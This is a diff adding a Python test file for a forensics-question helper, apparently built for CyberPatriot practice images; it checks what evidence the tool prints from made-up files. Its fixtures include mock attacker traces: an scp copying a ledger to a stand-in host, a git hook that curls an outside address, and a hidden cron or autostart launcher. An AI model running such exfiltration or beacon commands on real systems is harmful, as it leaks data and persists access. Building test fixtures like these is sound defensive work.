@@ -1,0 +1,273 @@
+#!/usr/bin/env python3
+"""Offline tests of forensics-answer.py's evidence view (look-only runs and --show): what is printed under a question.
+Every file is made up in a temp directory and the module's search paths point there; nothing on the host is read
+except standard programs (file, git).
+
+Run: python3 -I -B tests/test-forensics-show.py   (prints "ok", or one FAIL line per broken case)
+"""
+import base64, builtins, bz2, gzip, importlib.util, lzma, os, pwd, shutil, sqlite3, subprocess, sys, tempfile, time
+
+root = os.path.join(os.path.dirname(os.path.abspath(__file__)), "..")
+sys.dont_write_bytecode = True
+sys.argv = ["forensics-answer.py"]
+spec = importlib.util.spec_from_file_location("fa", os.path.join(root, "forensics-answer.py"))
+fa = importlib.util.module_from_spec(spec)
+spec.loader.exec_module(fa)
+fails = 0
+
+
+def check(name, cond, out=""):
+    global fails
+    if not cond:
+        fails += 1
+        print(f"FAIL {name}" + ("\n  " + "\n  ".join(out.splitlines()[:80]) if out else ""))
+
+
+def w(path, data, mode=None, mtime=None):
+    os.makedirs(os.path.dirname(path), exist_ok=True)
+    with open(path, "wb") as f:
+        f.write(data.encode() if isinstance(data, str) else data)
+    if mode is not None:
+        os.chmod(path, mode)
+    if mtime is not None:
+        os.utime(path, (mtime, mtime))
+    return path
+
+
+d = os.path.realpath(tempfile.mkdtemp(prefix="fshow-"))
+me = os.getuid()
+homes = {u: f"{d}/home/{u}" for u in ("tobiah", "wrenna")}
+users = [pwd.struct_passwd((u, "x", 1000 + i, 1000 + i, u, h, "/bin/sh")) for i, (u, h) in enumerate(homes.items())]
+users.append(pwd.struct_passwd(("daemonish", "x", 120, 120, "svc", f"{d}/var/lib/daemonish", "/usr/sbin/nologin")))
+for h in homes.values():
+    os.makedirs(h, exist_ok=True)
+
+fa.ev_users = lambda: users
+fa.home_dirs = lambda: sorted(homes.values())
+fa.unit_dirs = lambda: [f"{d}/etc/systemd/system", f"{d}/lib/systemd/system"]
+fa.EV_SEARCH_ROOTS = [f"{d}/etc", f"{d}/home", f"{d}/srv", f"{d}/opt", f"{d}/var/lib", f"{d}/var/log"]
+fa.EV_CONF_DIRS = [f"{d}/etc", f"{d}/usr/local/etc"]
+fa.EV_CONF_GLOB_DIRS = [f"{d}/usr/local/etc"]
+fa.EV_LOG_DIR = f"{d}/var/log"
+fa.EV_CRON_DIRS = [f"{d}/var/spool/cron/crontabs"]
+fa.EV_MAIL_DIRS = [f"{d}/var/mail"]
+fa.EV_RC_FILES = [f"{d}/etc/rc.conf"]
+fa.EV_RC_DIRS = [f"{d}/etc/rc.conf.d"]
+fa.EV_RCD_DIRS = [f"{d}/usr/local/etc/rc.d"]
+fa.EV_SKEL_DIRS = [f"{d}/etc/skel"]
+fa.EV_SKIP_PREFIXES = fa.EV_SKIP_PREFIXES + [f"{d}/opt/CyberPatriot"]
+fa.EV_CACHE["known"] = {"lanternd", "quokka-sync", "cron"}
+fa.which = lambda n: shutil.which(n) if n == "git" else None  # no journalctl
+
+
+def show(q, seconds=60):
+    fa.EV_CACHE.pop("index", None)
+    return "\n".join(fa.evidence_lines(q, seconds))
+
+
+T0 = 1767225600  # 2026-01-01 00:00:00 UTC
+
+# ---------------- rule 1: files and folders the question names
+w(f"{d}/etc/lantern/beacon.list", "north 10.9.8.7\nsouth 10.9.8.6\n", 0o640, T0)
+w(f"{d}/srv/maps/harbour.yml", "dock: seven\nkeeper: ostrava\n")
+w(f"{d}/srv/maps/tides.txt", "high at noon\n")
+w(f"{homes['wrenna']}/.pgpass", "db.lantern.test:5432:*:wrenna:mossy-anchor-12\n")
+w(f"{homes['wrenna']}/notes/alpha.txt", "first note\n")
+w(f"{homes['wrenna']}/notes/beta.txt", "second note\n")
+out = show(f"Which beacon in {d}/etc/lantern/beacon.list points south?")
+check("abs path: owner, mode, mtime, contents", "-- file the question names" in out and "mode 0640" in out
+      and "modified 2026-01-01 00:00:00 UTC" in out and "| south 10.9.8.6" in out and "owner " in out, out)
+out = show(f"Look at {d}/srv/maps/*.txt.")
+check("glob path", "| high at noon" in out and "harbour" not in out, out)
+out = show("What is in harbour.yml? And in ~wrenna/notes, and what host does .pgpass name?")
+check("bare file name found by search", '"harbour.yml" found by name' in out and "| keeper: ostrava" in out, out)
+check("~user folder: listing and small files", ", folder (" + homes["wrenna"] + "/notes)" in out and "alpha.txt" in out
+      and "| first note" in out and "| second note" in out, out)
+check("dot-file name found by search", '".pgpass" found by name' in out and "mossy-anchor-12" in out, out)
+
+# ---------------- rule 2: accounts the question names
+h = homes["tobiah"]
+w(f"{h}/.zsh_history", f": {T0 + 60}:4;scp ledger.ods drop@203.0.113.40:/in\n: {T0 + 120}:0;ls\n")
+w(f"{h}/.history", f"#+{T0 + 3600}\nsetenv LANTERN on\n")
+w(f"{h}/.bash_history", f"#{T0 + 7200}\nwhoami\n")
+w(f"{h}/.psql_history", "select * from crew where rank='bosun';\n")
+w(f"{h}/Maildir/new/1767225600.M1.box", "From: deck@lantern.test\nTo: tobiah@lantern.test\nSubject: =?utf-8?q?gangway_c=C3=B3de?=\n"
+  "MIME-Version: 1.0\nContent-Type: text/plain; charset=utf-8\nContent-Transfer-Encoding: quoted-printable\n\nThe gangway code is=\n 7731=2E\n")
+w(f"{d}/var/spool/cron/crontabs/tobiah", "*/5 * * * * /home/tobiah/.lamp/flicker.sh\n")
+w(f"{h}/.config/autostart/flicker.desktop", "[Desktop Entry]\n# made up\nExec=/home/tobiah/.lamp/flicker.sh\n")
+w(f"{d}/etc/skel/.profile", "umask 022\nPATH=$HOME/bin:$PATH\n")
+w(f"{h}/.profile", "umask 022\nPATH=$HOME/bin:$PATH\n/home/tobiah/.lamp/flicker.sh &\n")
+w(f"{h}/.quokka-sync/remote.cfg", "endpoint = sync.quokka.test\n")
+git = shutil.which("git")
+if git:
+    repo = f"{h}/dock-tools"
+    os.makedirs(repo)
+    env = dict(os.environ, GIT_AUTHOR_NAME="t", GIT_AUTHOR_EMAIL="t@lantern.test", GIT_COMMITTER_NAME="t",
+               GIT_COMMITTER_EMAIL="t@lantern.test", GIT_CONFIG_GLOBAL="/dev/null", GIT_CONFIG_NOSYSTEM="1")
+    for a in (["init", "-q"], ["commit", "-q", "--allow-empty", "-m", "add mooring list"]):
+        subprocess.run([git, "-C", repo] + a, env=env, check=True, capture_output=True)
+    w(f"{repo}/.git/hooks/post-commit", "#!/bin/sh\ncurl -s http://203.0.113.41/c\n", 0o755)
+ff = f"{h}/.mozilla/firefox/ab12cd.default-release/places.sqlite"
+os.makedirs(os.path.dirname(ff))
+con = sqlite3.connect(ff)
+con.executescript("create table moz_places(id integer primary key, url text, title text, last_visit_date integer);"
+                  "create table moz_historyvisits(id integer primary key, place_id integer, visit_date integer);")
+con.execute("insert into moz_places values(1, 'https://old.lantern.test/', 'old', ?)", (T0 * 1000000,))
+con.execute("insert into moz_places values(2, 'https://paste.quokka.test/r/9', 'drop', ?)", ((T0 + 99) * 1000000,))
+con.execute("insert into moz_historyvisits values(1, 1, ?)", (T0 * 1000000,))
+con.execute("insert into moz_historyvisits values(2, 2, ?)", ((T0 + 99) * 1000000,))
+con.commit()
+con.close()
+out = show("Which file did tobiah's quokka-sync copy leave on the remote side?")
+check("zsh history, time converted", "[2026-01-01 00:01:00 UTC, 4 s] scp ledger.ods" in out, out)
+check("tcsh history #+EPOCH converted", "# 2026-01-01 01:00:00 UTC" in out and "setenv LANTERN on" in out, out)
+check("bash history #EPOCH converted", "# 2026-01-01 02:00:00 UTC" in out, out)
+check("program history (psql)", "program history of tobiah" in out and "rank='bosun'" in out, out)
+check("Maildir mail, RFC 2047 subject and quoted-printable body", "Subject: gangway códe" in out and "The gangway code is 7731." in out, out)
+check("crontab", "crontab of tobiah" in out and "flicker.sh" in out, out)
+check("autostart entry, comments left out", "autostart entry of tobiah" in out and "Exec=/home/tobiah/.lamp/flicker.sh" in out
+      and "# made up" not in out, out)
+check("start-up file: only lines not in the skeleton", "| /home/tobiah/.lamp/flicker.sh &" in out and "| umask 022" not in out, out)
+check("newest files in the home", "newest files in the home of tobiah" in out, out)
+check("browser history, newest first", out.find("paste.quokka.test/r/9") != -1 and
+      out.find("paste.quokka.test/r/9") < out.find("old.lantern.test") and "2026-01-01 00:01:39 UTC" in out, out)
+check("dot-folder of a named program", "program folder of tobiah" in out and "endpoint = sync.quokka.test" in out, out)
+if git:
+    check("git reflog and hook", "-- git reflog" in out and "add mooring list" in out and "-- git hook" in out
+          and "203.0.113.41" in out, out)
+else:
+    print("SKIP git: no git program")
+out = show("What did the user wrenna store? Ignore daemonish.")
+check("account named without possessive", "newest files in the home of wrenna" in out, out)
+check("system account only when named as an account", "daemonish" not in out.split("evidence:")[1].replace("Ignore daemonish", ""), out)
+
+# ---------------- rule 3: programs and services the question names
+w(f"{d}/etc/lanternd/lanternd.conf", "# beam settings\n\nbeam = wide\n; old: narrow\nrelay = 198.51.100.62\n")
+w(f"{d}/lib/systemd/system/lanternd.service", "[Service]\n# runs it\nExecStart=/usr/sbin/lanternd\nEnvironment=GLOW=7\n")
+w(f"{d}/etc/systemd/system/lanternd.service.d/override.conf", "[Service]\nEnvironment=RELAY_TOKEN=ember\n")
+w(f"{d}/etc/rc.conf", 'hostname="pier"\nlanternd_enable="YES"\nlanternd_flags="-r 198.51.100.62"\nsshd_enable="YES"\n')
+w(f"{d}/var/log/lanternd.log", "beam on\nrelay 198.51.100.62 accepted\n")
+w(f"{d}/var/log/lanternd.log.1.gz", gzip.compress(b"rotated gz: relay 198.51.100.63\n"))
+w(f"{d}/var/log/lanternd.log.2.bz2", bz2.compress(b"rotated bz2: relay 198.51.100.64\n"))
+w(f"{d}/var/log/lanternd.log.3.xz", lzma.compress(b"rotated xz: relay 198.51.100.65\n"))
+w(f"{d}/var/log/syslog", "Jan  1 00:00:01 pier lanternd[42]: started\nJan  1 00:00:02 pier other[7]: unrelated\n")
+w(f"{d}/var/log/syslog.1.gz", gzip.compress(b"Dec 31 23:59:59 pier lanternd[41]: stopping\n"))
+out = show("Which relay does the lanternd service send to?")
+check("configuration without comments", "configuration of lanternd" in out and "| beam = wide" in out and "| relay = 198.51.100.62" in out
+      and "beam settings" not in out and "old: narrow" not in out, out)
+check("systemd unit, Environment and drop-in", "systemd unit of lanternd" in out and "Environment=GLOW=7" in out
+      and "systemd drop-in of lanternd" in out and "RELAY_TOKEN=ember" in out, out)
+check("rc.conf lines naming it", 'lanternd_flags="-r 198.51.100.62"' in out and "sshd_enable" not in out, out)
+check("own logs, rotated and compressed", all(s in out for s in ("relay 198.51.100.62 accepted", "rotated gz", "rotated bz2", "rotated xz")), out)
+check("general log lines naming it", "lanternd[42]: started" in out and "lanternd[41]: stopping" in out and "unrelated" not in out, out)
+
+# ---------------- rule 4: not text, and encoded lines
+blob = b"\x7fELF\x02\x01\x01\0" + b"\0" * 40 + b"beacon-relay-key\0" + os.urandom(300)
+w(f"{d}/srv/bin/lamp.bin", blob)
+out = show(f"What does {d}/srv/bin/lamp.bin contain?")
+import hashlib
+check("binary: type, size, sums, strings, hex", "not text" in out and "type: " in out and f"size {len(blob)}" in out
+      and hashlib.sha256(blob).hexdigest() in out and hashlib.md5(blob).hexdigest() in out
+      and "beacon-relay-key" in out and "00000000  7f 45 4c 46" in out, out)
+w(f"{d}/srv/enc.txt", "a: " + base64.b64encode(b"meet at the third bollard").decode() + "\nb: 6c616e7465726e2d6b6579\n"
+  "c: Gur cnffjbeq vf gur xrl sbe gur ebbg\nd: q=sea%20glass%2Fgreen\n")
+out = show(f"Decode {d}/srv/enc.txt")
+check("decodings: base64, hex, rot13, url", "'meet at the third bollard'" in out and "'lantern-key'" in out
+      and "The password is the key for the root" in out and "q=sea glass/green" in out, out)
+
+# ---------------- rule 5: SQLite and mail
+db = f"{d}/var/lib/tally/crew.db"
+os.makedirs(os.path.dirname(db))
+con = sqlite3.connect(db)
+con.executescript("create table shifts(id integer primary key, who text, post text); create table unused(x);")
+for i in range(1, 9):
+    con.execute("insert into shifts(who, post) values(?, ?)", (f"sailor{i}", f"post{i}"))
+con.commit()
+con.close()
+out = show(f"Who has the last shift in {db}?")
+check("sqlite: tables and newest rows", "tables: shifts, unused" in out and "8 row(s), newest first" in out
+      and "8 | sailor8 | post8" in out and "sailor1 " not in out and "empty tables: unused" in out, out)
+w(f"{d}/var/mail/wrenna", "From deck@lantern.test Thu Jan  1 00:00:00 2026\nFrom: =?UTF-8?B?SGFyYm91ciBNYXN0ZXI=?= <hm@lantern.test>\n"
+  "Subject: =?UTF-8?B?bmV3IG1vb3JpbmcgcGlu?=\nContent-Type: text/plain\nContent-Transfer-Encoding: base64\n\n"
+  + base64.b64encode(b"The mooring pin is 5527\n").decode() + "\n")
+out = show("What pin was in the mail wrenna got?")
+check("mbox: decoded headers and base64 body", "From: Harbour Master <hm@lantern.test>" in out and "Subject: new mooring pin" in out
+      and "The mooring pin is 5527" in out, out)
+
+# ---------------- limits
+w(f"{d}/srv/long.txt", "".join(f"row {i}\n" for i in range(1, 201)))
+out = show(f"What is on the last row of {d}/srv/long.txt?")
+check("cut notice with the command to see the rest", "| row 60" in out and "| row 61" not in out
+      and "[cut: 140 more line(s)" in out and f"see all: sudo cat {d}/srv/long.txt" in out, out)
+w(f"{d}/srv/wide.txt", ("x" * 250 + "\n") * 40)
+out = show(f"Look at {d}/srv/wide.txt")
+check("4 KB limit", out.count("| xxx") < 40 and "[cut: " in out, out)
+real_raw = fa.ev_raw
+fa.ev_raw = lambda p, *a, **k: (_ for _ in ()).throw(OSError("made-up read error")) if p.endswith("one.txt") else real_raw(p, *a, **k)
+w(f"{d}/srv/one.txt", "first\n")
+w(f"{d}/srv/two.txt", "second survives\n")
+out = show(f"Compare {d}/srv/one.txt and {d}/srv/two.txt")
+fa.ev_raw = real_raw
+check("a failing item does not stop the next", "could not be read: OSError: made-up read error" in out and "| second survives" in out, out)
+out = show(f"Compare {d}/srv/one.txt and {d}/srv/two.txt", seconds=0)
+check("time budget used up is reported", "time budget for this question used up" in out and "second survives" not in out, out)
+w(f"{d}/etc/shadow", "tobiah:$6$madeup$hashhashhash:19000:0:99999:7:::\n")
+w(f"{d}/srv/keys/deploy", "-----BEGIN OPENSSH PRIVATE KEY-----\nbWFkZXVwa2V5\n-----END OPENSSH PRIVATE KEY-----\n")
+w(f"{d}/srv/keys/id_ed25519", "made-up key body\n")
+out = show(f"Check {d}/etc/shadow, {d}/srv/keys/deploy and {d}/srv/keys/id_ed25519")
+check("password hashes and private keys are not printed", "hashhashhash" not in out and "bWFkZXVwa2V5" not in out
+      and "made-up key body" not in out and "(not printed: password hashes)" in out and "(not printed: private key)" in out, out)
+
+# ---------------- the scoring engine, the image build and the toolkit are never read
+w(f"{d}/opt/CyberPatriot/report.html", "ENGINE-ONE\n")
+w(f"{d}/var/lib/bluefire/state.json", "ENGINE-TWO\n")
+w(f"{d}/srv/scoring/checks.txt", "ENGINE-THREE\n")
+w(f"{d}/etc/lanternd/bluefire-seed.conf", "ENGINE-FOUR\n")
+touched = []
+wrap = {}
+for mod, name in ((builtins, "open"), (os, "listdir"), (os, "scandir"), (os, "lstat"), (os, "stat"), (shutil, "copyfile"), (subprocess, "run")):
+    orig = getattr(mod, name)
+    def rec(*a, _o=orig, **k):
+        touched.append(a[0] if a else None)
+        return _o(*a, **k)
+    wrap[(mod, name)] = orig
+    setattr(mod, name, rec)
+try:
+    out = show(f"Read {d}/opt/CyberPatriot/report.html, {d}/var/lib/bluefire/state.json, {d}/srv/scoring/checks.txt, "
+               f"state.json, checks.txt, {root}/config.conf.example and the lanternd service. Then {d}/srv/maps/tides.txt.")
+finally:
+    for (mod, name), orig in wrap.items():
+        setattr(mod, name, orig)
+bad = [t for t in touched if isinstance(t, (str, bytes, list)) and any(
+    s in str(t) for s in ("CyberPatriot", "bluefire", "/scoring", os.path.realpath(root) + "/config.conf"))]
+check("engine folders never opened, listed or stat'ed", not bad, "\n".join(map(str, bad[:10])))
+check("engine contents not printed", not any(f"ENGINE-{n}" in out for n in ("ONE", "TWO", "THREE", "FOUR"))
+      and "config.conf.example" not in out.split("evidence:")[1].split("\n", 1)[1], out)
+check("the rest still shown", "| high at noon" in out and "configuration of lanternd" in out, out)
+check("ev_skipped rules", fa.ev_skipped("/opt/CyberPatriot/x") and fa.ev_skipped("/var/lib/bluefire") and
+      fa.ev_skipped("/usr/local/lib/bluefire/a") and fa.ev_skipped("/srv/Scoring-data") and fa.ev_skipped(fa.TOOLKIT + "/lib")
+      and not fa.ev_skipped("/etc/hosts"))
+
+# ---------------- main(): look-only and --show print the evidence, --apply does not
+q = os.path.join(homes["wrenna"], "Desktop", "Forensics Question 1.txt")
+w(q, "Forensics Question 1\n\n" + "=" * 79 + f"\nWhat is the keeper's name in {d}/srv/maps/harbour.yml?\nANSWER: <Type Answer Here>\n")
+import io, contextlib
+fa.os.geteuid = lambda: 0
+fa.KINDS = []  # the solvers read the real machine; only the evidence view is tested here
+for flags, want in (([], True), (["--show"], True), (["--apply"], False)):
+    fa.sys.argv = ["forensics-answer.py"] + flags + [q]
+    fa.APPLY, fa.SHOW, fa.FILES = "--apply" in flags, "--show" in flags, [q]
+    fa.EV_CLOCK.update(start=None, deadline=None)
+    buf = io.StringIO()
+    with contextlib.redirect_stdout(buf):
+        try:
+            fa.main()
+        except OSError:
+            pass
+    o = buf.getvalue()
+    check(f"main {flags or 'look-only'} evidence printed={want}", ("| keeper: ostrava" in o) == want, o)
+    check(f"main {flags} --show has no tries", ("tried:" in o) != ("--show" in flags) or "--apply" in flags, o)
+
+shutil.rmtree(d, ignore_errors=True)
+print("ok" if not fails else f"{fails} failed")
+sys.exit(1 if fails else 0)
